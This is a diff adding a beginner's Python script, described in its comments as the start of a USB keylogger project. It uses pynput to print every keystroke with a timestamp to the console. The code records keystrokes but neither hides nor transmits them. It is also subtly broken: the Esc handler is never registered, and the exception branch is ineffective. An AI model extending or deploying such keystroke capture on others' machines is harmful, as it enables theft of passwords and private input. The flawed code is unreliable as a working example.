@@ -1,0 +1,37 @@
+#usb key logger project name pending 
+#using advance key logger as refrence 
+#2025 - 08 - 28 20:38 starting on project song chosen for coding felt sentient might delete 
+#2025 - 08 - 28 21:36 finshed it but i forgot to wirte entre but wrote time i wrote this entry 21:53
+#
+#
+#
+#
+#
+#_________________________________________________________________________________________
+from pynput import keyboard
+import time    
+#import logger
+import os
+#______________main_code______________________
+
+def on_press(key):# def what key is pressed
+    try:
+        print(f"{key} pressed at {time.ctime()}")  #log the key and time
+    except KeyError:
+        
+        print(f"Special key {key} pressed at {time.ctime()}")#log special keys and time
+def on_release(key):
+    if key == keyboard.Key.esc: 
+        # Stop listener
+        print("Exiting")
+        return False    
+    
+# Collect events until released
+with keyboard.Listener(on_press=on_press) as listener:
+    listener.join()
+#_____________________________________________
+
+
+
+
+
